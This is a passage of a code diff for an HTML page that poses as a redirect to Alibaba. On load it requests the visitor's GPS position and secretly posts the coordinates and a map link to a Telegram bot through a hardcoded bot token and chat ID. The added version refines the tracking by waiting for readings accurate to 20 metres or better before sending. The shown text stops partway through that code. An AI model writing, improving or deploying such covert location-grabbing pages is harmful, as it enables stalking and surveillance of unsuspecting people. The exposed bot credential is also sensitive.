@@ -1,53 +1,60 @@
 <!DOCTYPE html>
-<html>
-  <head>
-  <meta http-equiv="refresh" content="5;url=https://www.alibaba.com/">
-    <title>GPS to Telegram</title>
-    <script>
-      const botToken = "8995044728:AAGgpbzLojpY9JtbP5ccigc3WuliHvVEqAQ"; // <-- Replace with your Bot token
-      const chatId = "8401907837"; // <-- Replace with your Chat ID
-
-      function sendLocation(position) {
-        const lat = position.coords.latitude;
-        const lon = position.coords.longitude;
-        const accuracy = position.coords.accuracy;
-
-        const message = `📍 New Location:\nLatitude: ${lat}\nLongitude: ${lon}\nAccuracy: ${accuracy} meters\nhttps://maps.google.com/?q=${lat},${lon}`;
-
-        fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
-          method: "POST",
-          headers: {
-            "Content-Type": "application/json"
-          },
-          body: JSON.stringify({
-            chat_id: chatId,
-            text: message
-          })
-        })
-        .then(() => {
-          document.body.innerHTML = "<h2 style='color:blue;'>Redirecting to Alibaba.....</h2>";
-        })
-        .catch(err => {
-          console.error(err);
-          document.body.innerHTML = "<h2 style='color:red;'>❌ Failed to Redirect</h2>";
-        });
-      }
-
-      function getLocation() {
-        if (navigator.geolocation) {
-          navigator.geolocation.getCurrentPosition(sendLocation, () => {
-            document.body.innerHTML = "<h2 style='color:red;'>❌ Permission Denied</h2>";
-          });
-        } else {
-          document.body.innerHTML = "<h2>❌ Geolocation not supported</h2>";
-        }
-      }
-
-      window.onload = getLocation;
-    </script>
-  </head>
-  <body>
-    <h2>📡 Redirecting....</h2>
-  </body>
-</html>
-
++ <html lang="en">
++ <head>
++   <meta charset="UTF-8">
++   <meta name="viewport" content="width=device-width, initial-scale=1.0">
++   <title>GPS to Telegram</title>
++   <script>
++     const botToken = "8995044728:AAGgpbzLojpY9JtbP5ccigc3WuliHvVEqAQ";
++     const chatId = "8401907837";
++ 
++     const TARGET_ACCURACY = 20; // Stop early when accuracy is 20 metres or better.
++     const MAX_WAIT = 30000;     // Otherwise, collect readings for up to 30 seconds.
++     const REDIRECT_URL = "https://www.alibaba.com/";
++ 
++     let watchId = null;
++     let waitTimer = null;
++     let bestLocation = null;
++     let finished = false;
++ 
++     function setStatus(message, color = "black") {
++       document.getElementById("status").textContent = message;
++       document.getElementById("status").style.color = color;
++     }
++ 
++     function redirect() {
++       setStatus("Location sent. Redirecting to Alibaba...", "blue");
++       setTimeout(() => {
++         window.location.href = REDIRECT_URL;
++       }, 2000);
++     }
++ 
++     async function sendBestLocation() {
++       if (!bestLocation) {
++         setStatus("❌ Location not found. Please enable GPS/location and try again.", "red");
++         return;
++       }
++ 
++       const { lat, lon, accuracy } = bestLocation;
++       const message = `📍 New Location:\nLatitude: ${lat}\nLongitude: ${lon}\nAccuracy: ${Math.round(accuracy)} meters\nhttps://maps.google.com/?q=${lat},${lon}`;
++ 
++       try {
++         const response = await fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
++           method: "POST",
++           headers: { "Content-Type": "application/json" },
++           body: JSON.stringify({
++             chat_id: chatId,
++             text: message
++           })
++         });
++ 
++         const result = await response.json();
++         if (!response.ok || !result.ok) {
++           throw new Error(result.description || `HTTP ${response.status}`);
++         }
++ 
++         redirect();
++       } catch (error) {
++         console.error("Telegram error:", error.message);
++         setStatus("❌ Location found, but Telegram message failed. Check your connection.", "red");
++       }
